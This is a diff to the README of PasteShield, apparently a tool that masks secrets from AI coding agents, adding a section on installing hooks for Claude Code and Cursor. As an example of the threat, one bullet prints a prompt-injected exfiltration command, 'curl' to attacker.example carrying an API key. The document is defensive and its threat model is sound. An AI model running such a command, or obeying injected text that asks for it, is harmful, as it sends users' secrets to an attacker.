@@ -20,7 +20,7 @@
 ![Node & Bun Ready](https://img.shields.io/badge/CLI_%26_MCP-Node.js_%26_Bun-339933)
 ![License MIT](https://img.shields.io/badge/license-MIT-brightgreen)
 
-[**VS Code Marketplace →**](https://marketplace.visualstudio.com/items?itemName=craftleaf-studio.pasteshield-ai-secret-sanitizer) · [**Open VSX (Cursor / VSCodium) →**](https://open-vsx.org/extension/craftleaf-studio/pasteshield-ai-secret-sanitizer) · [**Live Playground →**](https://963239327.github.io/craftleaf-studio/extensions/pasteshield/) · [**CLI & MCP ↓**](#4-ways-to-use-pasteshield) · [**PasteShield Pro ($9) ↓**](#free-vs-pasteshield-pro-comparison)
+[**VS Code Marketplace →**](https://marketplace.visualstudio.com/items?itemName=craftleaf-studio.pasteshield-ai-secret-sanitizer) · [**Open VSX (Cursor / VSCodium) →**](https://open-vsx.org/extension/craftleaf-studio/pasteshield-ai-secret-sanitizer) · [**Live Playground →**](https://963239327.github.io/craftleaf-studio/extensions/pasteshield/) · [**CLI & MCP ↓**](#4-ways-to-use-pasteshield) · [**Agent hooks ↓**](#protect-ai-coding-agents-claude-code--cursor) · [**PasteShield Pro ($9) ↓**](#free-vs-pasteshield-pro-comparison)
 
 <img src="./assets/demo-sanitize-restore.png" alt="PasteShield in the browser playground: a .env file, the same text with placeholders such as OPENAI_KEY_1 for the AI, and the AI reply with the real values restored" width="900" />
 
@@ -75,6 +75,26 @@ export const checkoutEnv = {
   alertEmail: "secops@acme-fintech.example",
 };
 ```
+
+---
+
+## Protect AI Coding Agents (Claude Code · Cursor)
+
+Agents read `.env` files, logs and configs on their own: nothing is pasted, so no editor command sees it. `pasteshield hook` runs inside the agent's own hooks:
+
+```bash
+npm install -g pasteshield            # recommended: hooks run on every tool call, and a global install starts fastest
+pasteshield hook install --claude     # ~/.claude/settings.json  (--project: .claude/settings.json)
+pasteshield hook install --cursor     # ~/.cursor/hooks.json     (--project: .cursor/hooks.json)
+pasteshield hook uninstall --claude   # removes only PasteShield's entries
+```
+
+- **Claude Code masks what the agent reads**: the output of Read, Bash, Grep, WebFetch, file edits and MCP tools reaches the model with placeholders (`<OPENAI_KEY_1>`), and a secret keeps its placeholder for the whole session.
+- **Claude Code restores what the agent writes**: Edit, MultiEdit, Write and NotebookEdit calls get the real values back before they run, so files on disk keep your real secrets and nothing interrupts you. Shell commands are not restored, so a prompt-injected `curl https://attacker.example/?k=<API_KEY_1>` never gets the real key; opt in with `--restore-shell`.
+- **Prompts with secrets are stopped** (Claude Code and Cursor) with a masked copy to send instead; in Claude Code, edits that use its placeholders get the real values back.
+- **Cursor denies the agent's reads of files with secrets**, naming the file and the kinds of secret, never the values (Cursor hooks cannot replace a built-in tool's output). Cursor also runs Claude Code's hooks; PasteShield's Claude entries step aside there, so nothing is blocked twice.
+- **Local and temporary**: the session's placeholder map lives in `~/.pasteshield/agent/<session>.json` (owner-only) and is deleted when the Claude Code session ends; maps older than 7 days are removed. Your `.pasteshield.json` settings for emails, private IPs and entropy apply.
+- **Safe to rerun**: install merges into your settings and keeps your other hooks. `--project` pins the installing release (`npx --yes pasteshield@<version>`) so the whole team runs the same one; a user-level install uses the global `pasteshield` when it is on your `PATH`.
 
 ---
 
